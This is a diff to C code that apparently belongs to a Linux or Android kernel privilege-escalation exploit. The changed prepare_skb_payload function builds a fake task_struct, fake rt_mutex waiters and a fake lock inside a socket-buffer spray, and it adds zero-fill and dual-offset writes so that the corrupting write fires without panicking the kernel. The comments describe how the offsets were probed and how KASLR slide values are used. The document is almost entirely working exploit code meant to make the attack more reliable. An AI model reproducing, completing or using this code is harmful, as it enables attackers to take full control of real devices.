@@ -174,7 +174,7 @@ static struct mm_ctx post_ctx;
 static pid_t child_leak;
 
 uintptr_t page_base;
-static uintptr_t slide_w2_pi;
+uintptr_t slide_w2_pi;
 static int slide_use_w2;
 uintptr_t fake_lock;
 uintptr_t fake_w0;
@@ -744,17 +744,40 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
     put32(p, W0_OFF + FAKE_WAITER_WAKE_STATE_OFF, 0);
     put64(p, W0_OFF + FAKE_WAITER_WW_CTX_OFF, 0);
 
-    put32(p, FAKE_TASK_OFF + FAKE_TASK_USAGE_OFF, 0x100);
-    put32(p, FAKE_TASK_OFF + FAKE_TASK_PRIO_OFF, FAKE_TASK_PRIO);
-    put32(p, FAKE_TASK_OFF + FAKE_TASK_NORMAL_PRIO_OFF, FAKE_TASK_PRIO);
-    put32(p, FAKE_TASK_OFF + FAKE_TASK_PI_LOCK_OFF, 0);
     if (payload_mode == PAGE_PAYLOAD_FOPS) {
       put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF, 0);
       put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF + 0x08, 0);
-    } else if (slide_use_w2) {
-      /* fake_task->pi_waiters rooted at W2 (root + leftmost) */
+    } else {
+      /* Zero-fill the whole fake_task region first: unpainted fields keep
+       * the 0x41 skb fill otherwise, and any TRUE-offset field we failed
+       * to paint (pi offsets are probe-derived; the OSS-source computation
+       * disagrees by ~0x44) must read 0, never 0x41414141 — a garbage
+       * pi_blocked_on at [12] task_blocked_on_lock is an unmapped-read
+       * panic AFTER the write fires (evidence lost to the reboot). */
+      for (size_t z = 0; z < 0x1000; z += 8) {
+        put64(p, FAKE_TASK_OFF + z, 0);
+      }
+      put32(p, FAKE_TASK_OFF + FAKE_TASK_USAGE_OFF, 0x100);
+      put32(p, FAKE_TASK_OFF + FAKE_TASK_PRIO_OFF, FAKE_TASK_PRIO);
+      put32(p, FAKE_TASK_OFF + FAKE_TASK_NORMAL_PRIO_OFF, FAKE_TASK_PRIO);
+      put32(p, FAKE_TASK_OFF + FAKE_TASK_RT_PRIORITY_OFF, 0);
+      put32(p, FAKE_TASK_OFF + FAKE_TASK_POLICY_OFF, 0);
+      put32(p, FAKE_TASK_OFF + FAKE_TASK_PI_LOCK_OFF, 0);
+      /* runtime sched_class (needs KASLR_SLIDE env): protects the
+       * setprio non-bail path from the 0x41/wrong-kimage constant */
+      put64(p, FAKE_TASK_OFF + FAKE_TASK_SCHED_CLASS_OFF,
+            text_addr(FAIR_SCHED_CLASS));
+      /* pi fields painted at BOTH candidate offset sets (probe-derived
+       * 0x8b4-based vs OSS-source-computed 0x870-based); the wrong-set
+       * paints land in WALT ravg scratch — harmless for a never-enqueued
+       * fake task. */
       put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF, slide_w2_pi);
       put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF + 0x08, slide_w2_pi);
+      put64(p, FAKE_TASK_OFF + 0x880, slide_w2_pi);
+      put64(p, FAKE_TASK_OFF + 0x888, slide_w2_pi);
+      put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_TOP_TASK_OFF, pi_top_task);
+      put64(p, FAKE_TASK_OFF + 0x898, pi_top_task);
+      /* pi_blocked_on stays 0 at both 0x8d8 and 0x8a0 via the fill */
       /* W2 waiter: pi_tree = root marker, left = &W0.pi_tree, right = 0 */
       put64(p, W0_OFF + 0x60 + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x00, 1);
       put64(p, W0_OFF + 0x60 + FAKE_WAITER_PI_TREE_ENTRY_OFF + 0x08, 0);
@@ -766,11 +789,6 @@ int prepare_skb_payload(uintptr_t base, int payload_mode) {
       put64(p, W0_OFF + 0x60 + FAKE_WAITER_PI_TREE_DEADLINE_OFF, 0);
       put64(p, W0_OFF + 0x60 + FAKE_WAITER_TASK_OFF, SLIDE_INIT_TASK);
       put64(p, W0_OFF + 0x60 + FAKE_WAITER_LOCK_OFF, fake_lock);
-    } else {
-      put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF,
-            fake_w0 + FAKE_WAITER_PI_TREE_ENTRY_OFF);
-      put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_WAITERS_OFF + 0x08,
-            fake_w0 + FAKE_WAITER_PI_TREE_ENTRY_OFF);
     }
     put64(p, FAKE_TASK_OFF + FAKE_TASK_TASK_GROUP_OFF, task_group);
     put64(p, FAKE_TASK_OFF + FAKE_TASK_PI_TOP_TASK_OFF, pi_top_task);
